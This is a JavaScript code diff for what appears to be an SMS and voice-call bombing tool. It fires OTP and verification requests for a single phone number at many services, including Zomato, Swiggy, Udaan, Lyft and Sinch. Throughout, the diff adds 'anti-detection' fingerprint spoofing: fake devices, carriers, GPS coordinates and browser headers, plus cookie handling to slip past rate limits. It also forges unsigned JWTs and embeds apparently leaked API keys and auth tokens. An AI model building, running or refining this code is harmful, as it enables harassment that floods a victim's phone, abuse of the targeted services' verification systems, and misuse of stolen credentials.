@@ -1,5 +1,5 @@
 // ========================
-// Helper Functions
+// Anti-Detection Helper Functions
 // ========================
 
 function base64urlEncode(str) {
@@ -18,33 +18,161 @@ function generateUUID() {
 }
 
 function randomAndroidId() {
-    return Array.from({length: 8}, () => 
+    return Array.from({length: 8}, () =>
         Math.floor(Math.random() * 0xffff).toString(16).padStart(4, '0')
     ).join('');
 }
 
-function randomDeviceId() {
-    return randomAndroidId();
-}
+// ========================
+// Session Fingerprint (consistent per request session)
+// ========================
 
-function randomIP() {
-    return Math.floor(Math.random() * 255) + 1 + '.' + 
-           Math.floor(Math.random() * 256) + '.' + 
-           Math.floor(Math.random() * 256) + '.' + 
-           (Math.floor(Math.random() * 255) + 1);
-}
-
-function randomUserAgent() {
-    const androidVersions = ['9', '10', '11', '12', '13', '14'];
+function createFingerprint() {
+    const androidVersions = ['11', '12', '13', '14'];
     const androidVersion = androidVersions[Math.floor(Math.random() * androidVersions.length)];
-    const chromeVersions = ['120', '121', '122', '123', '124', '125', '126', '127', '128', '129', '130', '131', '132', '133', '134', '135', '136', '137', '138', '139', '140', '141', '142', '143', '144', '145', '146', '147', '148'];
+
+    const chromeVersions = ['120', '121', '122', '123', '124', '125', '126', '127', '128', '129', '130', '131', '132', '133', '134', '135', '136', '137', '138', '139', '140'];
     const chromeVersion = chromeVersions[Math.floor(Math.random() * chromeVersions.length)];
-    const models = ['RMX3081', 'SM-G998B', 'Pixel 6', 'OnePlus 9', 'SM-A528B', 'M2012K11AG', 'SM-N986B', 'Redmi Note 10', 'SM-G991B', 'Pixel 5'];
-    const model = models[Math.floor(Math.random() * models.length)];
-    const builds = ['RKQ1.211119.001', 'SP1A.210812.016', 'TP1A.220624.014', 'TQ3A.230901.001'];
-    const build = builds[Math.floor(Math.random() * builds.length)];
-    return `Mozilla/5.0 (Linux; Android ${androidVersion}; ${model} Build/${build}) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/${chromeVersion}.0.0.0 Mobile Safari/537.36`;
+
+    const devices = [
+        { model: 'RMX3081', build: 'RKQ1.211119.001', manufacturer: 'realme' },
+        { model: 'SM-G998B', build: 'TP1A.220624.014', manufacturer: 'samsung' },
+        { model: 'Pixel 6', build: 'SD1A.210817.036', manufacturer: 'Google' },
+        { model: 'OnePlus 9', build: 'RKQ1.211119.001', manufacturer: 'OnePlus' },
+        { model: 'SM-A528B', build: 'TP1A.220624.014', manufacturer: 'samsung' },
+        { model: 'M2012K11AG', build: 'RKQ1.211119.001', manufacturer: 'Xiaomi' },
+        { model: 'SM-N986B', build: 'TP1A.220624.014', manufacturer: 'samsung' },
+        { model: 'Redmi Note 10', build: 'RKQ1.211119.001', manufacturer: 'Xiaomi' },
+        { model: 'SM-G991B', build: 'TP1A.220624.014', manufacturer: 'samsung' },
+        { model: 'Pixel 5', build: 'RD1A.201105.003', manufacturer: 'Google' }
+    ];
+    const device = devices[Math.floor(Math.random() * devices.length)];
+
+    const carriers = [
+        { name: 'JIO 4G', b64: 'SklPIDRH', mcc: '405', mnc: '863' },
+        { name: 'Airtel', b64: 'QWlydGVs', mcc: '404', mnc: '10' },
+        { name: 'Vi', b64: 'VmkgSW5kaWE=', mcc: '404', mnc: '20' },
+        { name: 'BSNL', b64: 'QlNOTA==', mcc: '404', mnc: '64' }
+    ];
+    const carrier = carriers[Math.floor(Math.random() * carriers.length)];
+
+    const lat = 20 + Math.random() * 8;
+    const lng = 72 + Math.random() * 8;
+
+    return {
+        androidVersion,
+        chromeVersion,
+        device,
+        carrier,
+        location: lat.toFixed(7) + ',' + lng.toFixed(7),
+        userAgent: `Mozilla/5.0 (Linux; Android ${androidVersion}; ${device.model} Build/${device.build}) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/${chromeVersion}.0.0.0 Mobile Safari/537.36`,
+        browserUA: `Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/${chromeVersion}.0.0.0 Safari/537.36`,
+        deviceId: randomAndroidId(),
+        clientSessionId: generateUUID(),
+        timestamp: Date.now()
+    };
 }
+
+// ========================
+// Cookie Jar (in-memory per request)
+// ========================
+
+function createCookieJar() {
+    const cookies = {};
+    return {
+        set(name, value) { cookies[name] = value; },
+        get(name) { return cookies[name] || null; },
+        getAll() {
+            return Object.entries(cookies)
+                .map(([k, v]) => `${k}=${v}`)
+                .join('; ');
+        },
+        parseSetCookie(headers) {
+            const setCookie = headers.get('set-cookie');
+            if (!setCookie) return;
+            // Simple parser for single cookie
+            const [pair] = setCookie.split(';');
+            const [name, value] = pair.split('=');
+            if (name && value) {
+                cookies[name.trim()] = value.trim();
+            }
+        }
+    };
+}
+
+// ========================
+// API Call Function (with retry + backoff)
+// ========================
+
+async function callAPI(url, method, headers, data = null, options = {}) {
+    const {
+        retries = 2,
+        backoff = 800,
+        cookieJar = null,
+        timeout = 8000
+    } = options;
+
+    for (let attempt = 0; attempt <= retries; attempt++) {
+        if (attempt > 0) {
+            await new Promise(resolve => setTimeout(resolve, backoff * attempt));
+        }
+
+        try {
+            const controller = new AbortController();
+            const timeoutId = setTimeout(() => controller.abort(), timeout);
+
+            const fetchOptions = {
+                method: method,
+                headers: headers,
+                signal: controller.signal
+            };
+
+            if (data && method === 'POST') {
+                fetchOptions.body = data;
+            }
+
+            // Attach cookies if jar present
+            if (cookieJar) {
+                const cookieStr = cookieJar.getAll();
+                if (cookieStr) {
+                    fetchOptions.headers['Cookie'] = cookieStr;
+                }
+            }
+
+            const response = await fetch(url, fetchOptions);
+            clearTimeout(timeoutId);
+
+            // Parse cookies from response
+            if (cookieJar) {
+                cookieJar.parseSetCookie(response.headers);
+            }
+
+            const httpcode = response.status;
+            const responseText = await response.text();
+
+            // Success
+            if (httpcode >= 200 && httpcode < 300) {
+                return { response: responseText, httpcode: httpcode };
+            }
+
+            // Client error (except 429) — don't retry
+            if (httpcode >= 400 && httpcode < 500 && httpcode !== 429) {
+                return { response: responseText, httpcode: httpcode };
+            }
+
+            // 429 / 5xx — retry
+        } catch (error) {
+            if (attempt === retries) {
+                return { response: error.message, httpcode: 0 };
+            }
+        }
+    }
+    return { response: '', httpcode: 0 };
+}
+
+// ========================
+// Astroyogi Token Helpers
+// ========================
 
 function generateAstroyogiToken() {
     const header = JSON.stringify({ alg: 'none', typ: 'JWT' });
@@ -73,49 +201,10 @@ function generateAstroyogiWebToken() {
 }
 
 // ========================
-// API Call Function
+// API Functions (using fingerprint)
 // ========================
 
-async function callAPI(url, method, headers, data = null, retries = 2) {
-    for (let attempt = 0; attempt <= retries; attempt++) {
-        if (attempt > 0) {
-            await new Promise(resolve => setTimeout(resolve, 500 * attempt));
-        }
-        
-        try {
-            const options = {
-                method: method,
-                headers: headers
-            };
-            
-            if (data && method === 'POST') {
-                options.body = data;
-            }
-            
-            const response = await fetch(url, options);
-            const httpcode = response.status;
-            const responseText = await response.text();
-            
-            if (httpcode >= 200 && httpcode < 300) {
-                return { response: responseText, httpcode: httpcode };
-            }
-            if (httpcode >= 400 && httpcode < 500 && httpcode != 429) {
-                return { response: responseText, httpcode: httpcode };
-            }
-        } catch (error) {
-            if (attempt === retries) {
-                return { response: error.message, httpcode: 0 };
-            }
-        }
-    }
-    return { response: '', httpcode: 0 };
-}
-
-// ========================
-// API Functions
-// ========================
-
-async function api_astroyogi_generate(mobile) {
+async function api_astroyogi_generate(mobile, fp) {
     const url = 'https://chapp.astroyogi.com/api/UserAccountV3/GenerateOtpV3';
     const data = new URLSearchParams({
         MobileNumber: mobile,
@@ -123,57 +212,61 @@ async function api_astroyogi_generate(mobile) {
         CountryCode: 'IN',
         Plateform: 'Android',
         IsResend: 'false',
-        PhoneDeviceId: randomDeviceId()
+        PhoneDeviceId: fp.deviceId
     }).toString();
     const headers = {
         'Content-Type': 'application/x-www-form-urlencoded',
         'authorization': 'Bearer ' + generateAstroyogiToken(),
-        'User-Agent': randomUserAgent(),
-        'X-Forwarded-For': randomIP()
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json',
+        'Accept-Language': 'en-IN,en;q=0.9'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_astroyogi_voice(mobile) {
+async function api_astroyogi_voice(mobile, fp) {
     const url = 'https://comm.astroyogi.com/api/OtpComm/SendOtp';
     const data = JSON.stringify({
         countryCode: 'IN',
         mobileNumber: mobile,
         phoneCode: '91',
-        phoneDeviceId: randomDeviceId(),
+        phoneDeviceId: fp.deviceId,
         platform: 'Android',
         requestType: 'call'
     });
     const headers = {
         'Content-Type': 'application/json',
         'authorization': 'Bearer ' + generateAstroyogiToken(),
-        'User-Agent': randomUserAgent(),
-        'X-Forwarded-For': randomIP()
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json',
+        'Accept-Language': 'en-IN,en;q=0.9'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_astroyogi_web(mobile) {
+async function api_astroyogi_web(mobile, fp) {
     const url = 'https://comm.astroyogi.com/api/OtpComm/SendOtp';
     const data = JSON.stringify({
         phoneCode: '91',
         countryCode: 'IN',
         mobileNumber: mobile,
         platform: 'Web',
-        IpAddress: randomIP(),
+        IpAddress: '127.0.0.1',
         requestType: 'call',
         countryCodeByHeader: 'IN'
     });
     const headers = {
         'Content-Type': 'application/json',
         'authorization': 'Bearer ' + generateAstroyogiWebToken(),
-        'User-Agent': randomUserAgent(),
-        'X-Forwarded-For': randomIP()
+        'User-Agent': fp.browserUA,
+        'Accept': 'application/json',
+        'Origin': 'https://www.astroyogi.com',
+        'Referer': 'https://www.astroyogi.com/'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_zomato_sms(mobile) {
+async function api_zomato_sms(mobile, fp) {
     const url = 'https://accounts.zomato.com/login/phone';
     const data = new URLSearchParams({
         number: mobile,
@@ -186,12 +279,15 @@ async function api_zomato_sms(mobile) {
     }).toString();
     const headers = {
         'Content-Type': 'application/x-www-form-urlencoded',
-        'X-Forwarded-For': randomIP()
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json',
+        'Origin': 'https://www.zomato.com',
+        'Referer': 'https://www.zomato.com/'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_zomato_call(mobile) {
+async function api_zomato_call(mobile, fp) {
     const url = 'https://accounts.zomato.com/login/phone';
     const data = new URLSearchParams({
         number: mobile,
@@ -204,102 +300,109 @@ async function api_zomato_call(mobile) {
     }).toString();
     const headers = {
         'Content-Type': 'application/x-www-form-urlencoded',
-        'X-Forwarded-For': randomIP()
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json',
+        'Origin': 'https://www.zomato.com',
+        'Referer': 'https://www.zomato.com/'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_udaan_whatsapp(mobile) {
+async function api_udaan_whatsapp(mobile, fp) {
     const url = 'https://auth.udaan.com/api/otp/send?client_id=udaan-v2&whatsappConsent=true';
     const data = new URLSearchParams({ mobile: mobile }).toString();
     const headers = {
         'Content-Type': 'application/x-www-form-urlencoded;charset=UTF-8',
-        'X-Forwarded-For': randomIP()
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json',
+        'Origin': 'https://udaan.com',
+        'Referer': 'https://udaan.com/'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_udaan_call(mobile) {
+async function api_udaan_call(mobile, fp) {
     const url = 'https://auth.udaan.com/api/otp/send?client_id=udaan-v2&getOTPCall=true&whatsappConsent=false';
     const data = new URLSearchParams({ mobile: mobile }).toString();
     const headers = {
         'Content-Type': 'application/x-www-form-urlencoded;charset=UTF-8',
-        'X-Forwarded-For': randomIP()
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json',
+        'Origin': 'https://udaan.com',
+        'Referer': 'https://udaan.com/'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_clovia(mobile) {
+async function api_clovia(mobile, fp) {
     const url = 'https://www.clovia.com/api/v4/users/send-otp-on-call/';
     const data = JSON.stringify({ phone: mobile, is_signup: 'true', email: '', otp: '' });
     const headers = {
         'Content-Type': 'application/json',
         'secretkey': '_fxv&8)36e@kb8na3nj@azl@hzdkfmpaf)lf0+!kt4tu!=feea',
         'apikey': 'u(ihlye!wv)d6zpiyp@qxyqwlt)86#o%v^t%@ki-i@bm+18x7g',
-        'User-Agent': randomUserAgent(),
-        'X-Forwarded-For': randomIP()
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json',
+        'Origin': 'https://www.clovia.com',
+        'Referer': 'https://www.clovia.com/'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_swiggy(mobile) {
+async function api_swiggy(mobile, fp) {
     const url = 'https://profile.swiggy.com/api/v3/app/request_call_verification';
     const data = JSON.stringify({ mobile: mobile });
     const headers = {
         'Content-Type': 'application/json',
-        'User-Agent': 'Mozilla/5.0 (Linux; Android 13; SM-G998B Build/TP1A.220624.014) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36',
-        'X-Forwarded-For': '192.168.1.100'
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json',
+        'Origin': 'https://www.swiggy.com',
+        'Referer': 'https://www.swiggy.com/'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_indialends(mobile) {
+async function api_indialends(mobile, fp) {
     const url = 'https://indialends.com/pl/SP_MVResend';
     const data = 'MobileNumber=' + encodeURIComponent(mobile) + '&Mode=2';
     const headers = {
         'Content-Type': 'application/x-www-form-urlencoded; charset=UTF-8',
-        'sec-ch-ua-platform': '"Android"',
         'x-requested-with': 'XMLHttpRequest',
-        'user-agent': 'Mozilla/5.0 (Linux; Android 13; RMX3081 Build/RKQ1.211119.001) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/131.0.6778.135 Mobile Safari/537.36',
-        'accept': '*/*',
-        'sec-ch-ua': '"Android WebView";v="131", "Chromium";v="131", "Not_A Brand";v="24"',
-        'sec-ch-ua-mobile': '?1',
-        'origin': 'https://indialends.com',
-        'sec-fetch-site': 'same-origin',
-        'sec-fetch-mode': 'cors',
-        'sec-fetch-dest': 'empty',
-        'referer': 'https://indialends.com/personal-loan',
-        'accept-encoding': 'gzip, deflate, br, zstd',
-        'accept-language': 'en-GB,en-US;q=0.9,en;q=0.8',
-        'priority': 'u=1, i'
+        'User-Agent': fp.userAgent,
+        'Accept': '*/*',
+        'Origin': 'https://indialends.com',
+        'Referer': 'https://indialends.com/personal-loan',
+        'Accept-Language': 'en-GB,en-US;q=0.9,en;q=0.8'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_penpencil(mobile) {
+async function api_penpencil(mobile, fp) {
     const url = 'https://api.penpencil.co/v1/users/resend-otp?smsType=2';
     const data = JSON.stringify({ organizationId: '5eb393ee95fab7468a79d189', mobile: mobile });
     const headers = {
         'Content-Type': 'application/json',
-        'user-agent': 'okhttp/3.9.1',
-        'accept': '*/*',
-        'accept-encoding': 'gzip, deflate, br'
+        'User-Agent': 'okhttp/3.9.1',
+        'Accept': '*/*',
+        'Accept-Encoding': 'gzip, deflate, br'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_happi(mobile) {
+async function api_happi(mobile, fp) {
     const url = 'https://dev-services.happimobiles.com/api/user-login/homepage';
     const data = JSON.stringify({ phone: mobile });
     const headers = {
         'Content-Type': 'application/json',
-        'User-Agent': 'Mozilla/5.0 (Linux; Android 13; SM-G998B Build/TP1A.220624.014) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36',
-        'X-Forwarded-For': '192.168.1.100'
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json',
+        'Origin': 'https://www.happimobiles.com',
+        'Referer': 'https://www.happimobiles.com/'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_smartcoin(mobile) {
+async function api_smartcoin(mobile, fp) {
     const url = 'https://webapp.smartcoin.co.in/webflow/pre_auth/otp/request';
     const data = JSON.stringify({
         phone_number: mobile,
@@ -309,20 +412,18 @@ async function api_smartcoin(mobile) {
         onboarding_consent: true
     });
     const headers = {
-        'Host': 'webapp.smartcoin.co.in',
         'Content-Type': 'application/json',
-        'User-Agent': 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Mobile Safari/537.36',
-        'Accept-Encoding': 'gzip',
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json',
         'Origin': 'https://webapp.smartcoin.co.in',
         'Referer': 'https://webapp.smartcoin.co.in/',
         'package-name': 'in.rebase.app',
-        'version-code': '668',
-        'X-Forwarded-For': randomIP()
+        'version-code': '668'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_heyophone(mobile) {
+async function api_heyophone(mobile, fp) {
     const url = 'https://api.heyophone.com/heyo/v1/otp/send';
     const data = JSON.stringify({ country_code: '+91', number: mobile, via: 'call' });
     const headers = {
@@ -331,13 +432,13 @@ async function api_heyophone(mobile) {
         'Accept-Encoding': 'gzip',
         'Content-Type': 'application/json',
         'x-requested-with': 'XMLHttpRequest',
-        'x-device-id': 'f461d071a6b39dff',
+        'x-device-id': fp.deviceId,
         'x-device-type': 'android'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_dreamplug(mobile) {
+async function api_dreamplug(mobile, fp) {
     const url = 'https://app-prod.dreamplug.in/otp/v2/resend';
     const data = JSON.stringify({
         channel: 'voice',
@@ -352,50 +453,50 @@ async function api_dreamplug(mobile) {
         'x-device-id': generateUUID(),
         'x-application-id': generateUUID(),
         'x-os': 'android',
-        'x-os-version': String(Math.floor(Math.random() * 6) + 9),
-        'x-os-api-level': String(Math.floor(Math.random() * 7) + 28),
+        'x-os-version': fp.androidVersion,
+        'x-os-api-level': '33',
         'x-app-version': '4.8.5.4',
         'x-app-version-code': '40805004',
-        'user-agent': 'okhttp/' + (Math.floor(Math.random() * 2) + 3) + '.' + Math.floor(Math.random() * 10) + '.' + Math.floor(Math.random() * 10),
-        'X-Forwarded-For': randomIP()
+        'user-agent': 'okhttp/4.12.0',
+        'Accept': 'application/json'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_magicpin_send(mobile) {
+async function api_magicpin_send(mobile, fp) {
     const url = 'https://auth.magicpin.in/SendOtp/V2/';
     const data = JSON.stringify({
         phone_no: '91' + mobile.replace(/[^0-9]/g, ''),
         sms_service_flag: '0',
-        'app-version-name': '1.' + (Math.floor(Math.random() * 100) + 100) + '.' + Math.floor(Math.random() * 10),
-        'app-version': Math.floor(Math.random() * 1000) + 1000
+        'app-version-name': '1.200.5',
+        'app-version': 1200
     });
     const headers = {
         'Content-Type': 'application/json; charset=UTF-8',
-        'User-Agent': 'okhttp/' + (Math.floor(Math.random() * 2) + 3) + '.' + Math.floor(Math.random() * 10) + '.' + Math.floor(Math.random() * 10),
+        'User-Agent': 'okhttp/4.12.0',
         'package-name': 'com.magicpin.local',
-        'X-Forwarded-For': randomIP()
+        'Accept': 'application/json'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_magicpin_call(mobile) {
+async function api_magicpin_call(mobile, fp) {
     const url = 'https://auth.magicpin.in/SendOtpByCall/';
     const data = JSON.stringify({
         phone_no: '91' + mobile.replace(/[^0-9]/g, ''),
-        'app-version-name': '1.' + (Math.floor(Math.random() * 100) + 100) + '.' + Math.floor(Math.random() * 10),
-        'app-version': Math.floor(Math.random() * 1000) + 1000
+        'app-version-name': '1.200.5',
+        'app-version': 1200
     });
     const headers = {
         'Content-Type': 'application/json; charset=UTF-8',
-        'User-Agent': 'okhttp/' + (Math.floor(Math.random() * 2) + 3) + '.' + Math.floor(Math.random() * 10) + '.' + Math.floor(Math.random() * 10),
+        'User-Agent': 'okhttp/4.12.0',
         'package-name': 'com.magicpin.local',
-        'X-Forwarded-For': randomIP()
+        'Accept': 'application/json'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_nikita(mobile) {
+async function api_nikita(mobile, fp) {
     const url = 'https://test-api.nikita973280.workers.dev';
     const data = JSON.stringify({
         endpoint: 'comm',
@@ -405,13 +506,13 @@ async function api_nikita(mobile) {
     });
     const headers = {
         'Content-Type': 'application/json',
-        'User-Agent': randomUserAgent(),
-        'X-Forwarded-For': randomIP()
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_freenow(mobile) {
+async function api_freenow(mobile, fp) {
     const url = 'https://api.live.free-now.com/signupwithphoneservice/v3/passenger/challenge';
     const data = JSON.stringify({
         deviceId: generateUUID(),
@@ -421,25 +522,30 @@ async function api_freenow(mobile) {
     });
     const headers = {
         'Content-Type': 'application/json',
-        'user-agent': 'mytaxi_passenger/13.' + (Math.floor(Math.random() * 20) + 40) + '.0_' + (Math.floor(Math.random() * 100) + 2800) + ' ANDROID/' + (Math.floor(Math.random() * 4) + 11) + ' (RMX3081)',
-        'incognia-installation-id': Buffer.from(String(Math.floor(Math.random() * 900000) + 100000) + 
-                                            String(Math.floor(Math.random() * 900000) + 100000) +
-                                            String(Math.floor(Math.random() * 900000) + 100000) +
-                                            String(Math.floor(Math.random() * 900000) + 100000) +
-                                            String(Math.floor(Math.random() * 900000) + 100000)).toString('base64'),
+        'user-agent': 'mytaxi_passenger/13.50.0_3000 ANDROID/13 (RMX3081)',
+        'incognia-installation-id': Buffer.from(
+            String(Math.floor(Math.random() * 900000) + 100000) +
+            String(Math.floor(Math.random() * 900000) + 100000) +
+            String(Math.floor(Math.random() * 900000) + 100000) +
+            String(Math.floor(Math.random() * 900000) + 100000) +
+            String(Math.floor(Math.random() * 900000) + 100000)
+        ).toString('base64'),
         'session-id': generateUUID(),
         'x-myt-request-id': generateUUID(),
-        'X-Forwarded-For': randomIP()
+        'Accept': 'application/json'
     };
     return callAPI(url, 'POST', headers, data);
 }
 
-async function api_chaayos(mobile) {
+async function api_chaayos(mobile, fp) {
     const url = 'https://dine.chaayos.com/app-crm/v2/crm/v/r2-ivr/1000';
     const data = JSON.stringify({ mobileNumber: mobile });
     const headers = {
         'Content-Type': 'application/json',
-        'X-Forwarded-For': randomIP()
+        'User-Agent': fp.userAgent,
+        'Accept': 'application/json',
+        'Origin': 'https://dine.chaayos.com',
+        'Referer': 'https://dine.chaayos.com/'
     };
     return callAPI(url, 'POST', headers, data);
 }
@@ -448,30 +554,12 @@ async function api_chaayos(mobile) {
 // Lyft (Token + PhoneAuth)
 // ========================
 
-async function api_lyft(mobile) {
+async function api_lyft(mobile, fp) {
     const e164 = '+91' + mobile;
     const BASIC_AUTH = 'ZVNhdDctaXU5ZG9NOlp0dkxEejBuMS1rSlZ3a0l2eEM0aVNKMHlNdkp5ZFBx';
     const SESSION_TOKEN = 'eyJhIjoiZDFiMzY1YzkyM2VkZjUwNiIsImYiOiJmN2IyN2ZiYS0zYmNjLTQ4YWQtOTk2NC02ZTg1MzM3NGM3MzUiLCJoIjp0cnVlLCJrIjoiMzY1NTNiZTktNGNlOS00ZjQ2LWFjODItY2JkOGNiY2ZiZjk4In0=';
 
-    const devices = [
-        'Xiaomi Redmi 6', 'Xiaomi Redmi Note 8', 'Samsung SM-G950F',
-        'OnePlus ONEPLUS A5010', 'Realme RMX1801', 'Vivo V1824BA',
-        'Oppo CPH1909', 'Motorola Moto G5', 'Nokia TA-1053'
-    ];
-    const carriers = [
-        ['JIO 4G', 'SklPIDRH'],
-        ['Airtel', 'QWlydGVs'],
-        ['Vi', 'VmkgSW5kaWE='],
-        ['BSNL', 'QlNOTA==']
-    ];
-    const device = devices[Math.floor(Math.random() * devices.length)];
-    const carrier = carriers[Math.floor(Math.random() * carriers.length)];
-    const lat = 20 + Math.random() * 8;
-    const lng = 72 + Math.random() * 8;
-    const location = lat.toFixed(7) + ',' + lng.toFixed(7);
-    const browserUA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36';
-    const clientSessionId = generateUUID();
-    const timestamp = Date.now();
+    const cookieJar = createCookieJar();
 
     // STEP 1: Lyft Access Token
     const tokenUrl = 'https://api.lyft.com/oauth2/access_token';
@@ -481,25 +569,26 @@ async function api_lyft(mobile) {
         'x-path-template': '/oauth2/access_token',
         'authorization': 'Basic ' + BASIC_AUTH,
         'x-session': SESSION_TOKEN,
-        'x-client-session-id': clientSessionId,
+        'x-client-session-id': fp.clientSessionId,
         'accept-language': 'en_IN',
-        'user-device': device,
-        'user-agent': browserUA,
+        'user-device': fp.device.model,
+        'user-agent': fp.browserUA,
         'x-locale-language': 'en',
         'x-locale-region': 'IN',
         'x-device-density': '320',
         'x-design-id': 'X',
-        'x-location': location,
-        'x-timestamp-ms': String(timestamp),
+        'x-location': fp.location,
+        'x-timestamp-ms': String(fp.timestamp),
         'x-timestamp-source': 'system',
         'x-distance-unit': 'kilometers',
         'x-lyft-geo-region': 'GEO_REGION_UNKNOWN',
         'x-lyft-payload-compliance': 'COMPLIANCE_REGION_UNKNOWN',
-        'x-call-event-span-id': randomDeviceId(),
+        'x-call-event-span-id': fp.deviceId,
         'content-type': 'application/x-www-form-urlencoded',
         'accept-encoding': 'gzip'
     };
-    const tokenResult = await callAPI(tokenUrl, 'POST', tokenHeaders, 'grant_type=client_credentials');
+    const tokenResult = await callAPI(tokenUrl, 'POST', tokenHeaders, 'grant_type=client_credentials', { cookieJar });
+
     let bearer = null;
     try {
         const tokenJson = JSON.parse(tokenResult.response);
@@ -517,17 +606,17 @@ async function api_lyft(mobile) {
         'x-idl-source': 'pb.api.endpoints.v1.phone_auth.CreatePhoneAuthRequest',
         'authorization': 'Bearer ' + bearer,
         'x-session': SESSION_TOKEN,
-        'x-client-session-id': clientSessionId,
+        'x-client-session-id': fp.clientSessionId,
         'accept-language': 'en_IN',
-        'user-device': device,
-        'x-carrier': carrier[0],
-        'x-carrier-b64': carrier[1],
-        'user-agent': browserUA,
+        'user-device': fp.device.model,
+        'x-carrier': fp.carrier.name,
+        'x-carrier-b64': fp.carrier.b64,
+        'user-agent': fp.browserUA,
         'x-locale-language': 'en',
         'x-locale-region': 'IN',
         'x-device-density': '320',
         'x-design-id': 'X',
-        'x-location': location,
+        'x-location': fp.location,
         'x-timestamp-ms': String(Date.now()),
         'x-timestamp-source': 'system',
         'x-distance-unit': 'kilometers',
@@ -542,7 +631,7 @@ async function api_lyft(mobile) {
         message_format: 'sms_basic',
         client_configuration: 'release'
     });
-    const phoneResult = await callAPI(phoneUrl, 'POST', phoneHeaders, phonePayload);
+    const phoneResult = await callAPI(phoneUrl, 'POST', phoneHeaders, phonePayload, { cookieJar });
 
     return {
         response: JSON.stringify({
@@ -558,29 +647,8 @@ async function api_lyft(mobile) {
 // Sinch FlashCall
 // ========================
 
-async function api_sinch(mobile) {
+async function api_sinch(mobile, fp) {
     const e164 = '+91' + mobile;
-    const browserUA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36';
-
-    const deviceMetaList = [
-        { model: 'Redmi 6', idname: 'cereus', manufacturer: 'Xiaomi' },
-        { model: 'Redmi Note 8', idname: 'ginkgo', manufacturer: 'Xiaomi' },
-        { model: 'SM-G950F', idname: 'dreamlte', manufacturer: 'samsung' },
-        { model: 'ONEPLUS A5010', idname: 'OnePlus5T', manufacturer: 'OnePlus' },
-        { model: 'RMX1801', idname: 'RMX1801', manufacturer: 'realme' },
-        { model: 'V1824BA', idname: 'V1824BA', manufacturer: 'vivo' },
-        { model: 'CPH1909', idname: 'CPH1909', manufacturer: 'OPPO' },
-        { model: 'Moto G5', idname: 'cedric', manufacturer: 'motorola' },
-        { model: 'TA-1053', idname: 'TA-1053', manufacturer: 'Nokia' }
-    ];
-    const operators = [
-        { countryId: 'in', name: 'JIO 4G — Jio', isRoaming: false, mcc: '405', mnc: '863' },
-        { countryId: 'in', name: 'Airtel', isRoaming: false, mcc: '404', mnc: '10' },
-        { countryId: 'in', name: 'Vi', isRoaming: false, mcc: '404', mnc: '20' },
-        { countryId: 'in', name: 'BSNL', isRoaming: false, mcc: '404', mnc: '64' }
-    ];
-    const devMeta = deviceMetaList[Math.floor(Math.random() * deviceMetaList.length)];
-    const op = operators[Math.floor(Math.random() * operators.length)];
 
     const sinchPayload = JSON.stringify({
         identity: { endpoint: e164, type: 'number' },
@@ -588,13 +656,26 @@ async function api_sinch(mobile) {
         custom: null,
         reference: null,
         metadata: {
-            os: String(Math.floor(Math.random() * 6) + 9),
+            os: fp.androidVersion,
             platform: 'Android',
-            sdk: '2.1.' + Math.floor(Math.random() * 10),
+            sdk: '2.1.7',
             buildFlavor: 'production',
-            device: devMeta,
+            device: {
+                model: fp.device.model,
+                idname: fp.device.model.toLowerCase(),
+                manufacturer: fp.device.manufacturer
+            },
             simCardsInfo: {
-                '1': { sim: null, operator: op },
+                '1': {
+                    sim: null,
+                    operator: {
+                        countryId: 'in',
+                        name: fp.carrier.name + ' — ' + fp.carrier.name,
+                        isRoaming: false,
+                        mcc: fp.carrier.mcc,
+                        mnc: fp.carrier.mnc
+                    }
+                },
                 count: 1
             },
             simState: 'SIM_STATE_READY',
@@ -623,7 +704,7 @@ async function api_sinch(mobile) {
         'authorization': 'Application 7a57152c-ac30-4ed5-95ca-3bb3c1b562c2',
         'content-type': 'application/json; charset=utf-8',
         'accept-encoding': 'gzip',
-        'user-agent': browserUA
+        'user-agent': fp.browserUA
     };
 
     return callAPI('https://verificationapi-v1.sinch.com/verification/v1/verifications', 'POST', sinchHeaders, sinchPayload);
@@ -637,14 +718,14 @@ export default {
     async fetch(request, env, ctx) {
         const url = new URL(request.url);
